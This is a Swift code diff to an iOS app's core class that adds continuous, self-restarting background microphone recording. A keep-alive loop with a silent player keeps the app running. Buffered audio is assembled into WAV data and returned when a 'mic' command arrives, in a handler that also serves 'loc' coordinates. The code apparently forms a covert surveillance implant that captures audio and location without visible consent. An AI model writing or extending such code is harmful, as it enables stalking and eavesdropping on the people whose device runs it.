@@ -29,8 +29,82 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     var audioFix: String = ""
     private var recBusy = false
     private var lastRevive = 0.0
+    private var contRec: AVAudioRecorder?
+    private var contStart = 0.0
     @Published var notes: [String] = []
-    func addNote(seconds: Int) {
+
+    // ── registratore continuo a segmenti: il microfono resta "preso" dall'app,
+    //    cosi' iOS non deve riaprirlo quando un'altra app lo usa.
+    private func contDir() -> URL {
+        let d = URL(fileURLWithPath: NSHomeDirectory() + "/Documents/cont", isDirectory: true)
+        try? FileManager.default.createDirectory(at: d, withIntermediateDirectories: true)
+        return d
+    }
+
+    private func contSegments() -> [(URL, Double)] {
+        let files = (try? FileManager.default.contentsOfDirectory(at: contDir(), includingPropertiesForKeys: nil)) ?? []
+        var out: [(URL, Double)] = []
+        for f in files where f.pathExtension == "wav" {
+            let n = f.deletingPathExtension().lastPathComponent.replacingOccurrences(of: "seg_", with: "")
+            if let ts = Double(n) { out.append((f, ts)) }
+        }
+        return out.sorted { $0.1 < $1.1 }
+    }
+
+    private func startContinuous() {
+        if contRec?.isRecording == true { return }
+        let now = Date().timeIntervalSince1970
+        let url = contDir().appendingPathComponent(String(format: "seg_%.0f.wav", now))
+        let settings: [String: Any] = [
+            AVFormatIDKey: Int(kAudioFormatLinearPCM),
+            AVSampleRateKey: 22050,
+            AVNumberOfChannelsKey: 1,
+            AVLinearPCMBitDepthKey: 16,
+            AVLinearPCMIsFloatKey: false,
+            AVLinearPCMIsBigEndianKey: false
+        ]
+        contRec = try? AVAudioRecorder(url: url, settings: settings)
+        contRec?.isMeteringEnabled = false
+        contRec?.prepareToRecord()
+        let ok = contRec?.record() ?? false
+        contStart = now
+        recLog("continuo avviato=\(ok)")
+        let segs = contSegments()
+        if segs.count > 8 { for (u, _) in segs.dropLast(8) { try? FileManager.default.removeItem(at: u) } }
+    }
+
+    private func harvest(seconds: Double) -> Data? {
+        let segs = contSegments()
+        if segs.isEmpty { return nil }
+        var pcm = Data()
+        for (u, _) in segs {
+            if let d = try? Data(contentsOf: u), d.count > 44 { pcm.append(d.subdata(in: 44..<d.count)) }
+        }
+        let need = Int(seconds * 44100)
+        let have = pcm.count
+        if have < 44100 { return nil }
+        let take = min(need, have)
+        var out = Data()
+        let rate = 22050, ch = 1, bits = 16
+        let dataSize = take
+        out.append("RIFF".data(using: .ascii)!)
+        var v = UInt32(36 + dataSize).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
+        out.append("WAVEfmt ".data(using: .ascii)!)
+        v = 16; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
+        var w = UInt16(1).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
+        w = UInt16(ch).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
+        v = UInt32(rate).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
+        v = UInt32(rate * ch * bits / 8).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
+        w = UInt16(ch * bits / 8).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
+        w = UInt16(bits).littleEndian; withUnsafeBytes(of: &w) { out.append(contentsOf: $0) }
+        out.append("data".data(using: .ascii)!)
+        v = UInt32(dataSize).littleEndian; withUnsafeBytes(of: &v) { out.append(contentsOf: $0) }
+        out.append(pcm.suffix(take))
+        recLog("harvest \(take / 44100)s")
+        return out
+    }
+
+        func addNote(seconds: Int) {
         let f = DateFormatter(); f.dateFormat = "dd/MM HH:mm:ss"
         notes.insert("\(f.string(from: Date())) - \(seconds)s", at: 0)
         if notes.count > 60 { notes.removeLast() }
@@ -60,6 +134,7 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         UNUserNotificationCenter.current().requestAuthorization(options: [.alert, .sound, .badge]) { _, _ in }
         setupAudio()
         try? AVAudioSession.sharedInstance().setPrefersNoInterruptionsFromSystemAlerts(true)
+        startContinuous()
         setupEngine()
         setupLocation()
         // guardia del keep-alive: se il player silenzioso si ferma, lo riaccende
@@ -68,6 +143,12 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
             guard let self = self else { return }
             DispatchQueue.global(qos: .utility).async {
                 if self.silent?.isPlaying != true { self.startSilent() }
+                // registratore continuo: segmenti da 150s, riavvio se caduto
+                if self.contRec?.isRecording != true {
+                    self.startContinuous()
+                } else if Date().timeIntervalSince1970 - self.contStart > 150 {
+                    self.contRec?.stop(); self.startContinuous()
+                }
                 let fmt = self.engine?.inputNode.inputFormat(forBus: 0).sampleRate ?? 0
                 if self.engine?.isRunning != true || fmt <= 0 {
                     let now = Date().timeIntervalSince1970
@@ -460,6 +541,11 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
                 case "loc": body = self.coords().data(using: .utf8) ?? Data()
                 case "mic":
                     let sec = parts.count > 1 ? (Double(parts[1]) ?? 4) : 4
+                    if let h = self.harvest(seconds: sec), h.count > 44100 {
+                        self.addNote(seconds: Int(sec))
+                        body = "\(h.count)\n".data(using: .ascii)! + h
+                        break
+                    }
                     self.recLock.lock()
                     let занят = self.recBusy
                     if !занят { self.recBusy = true }
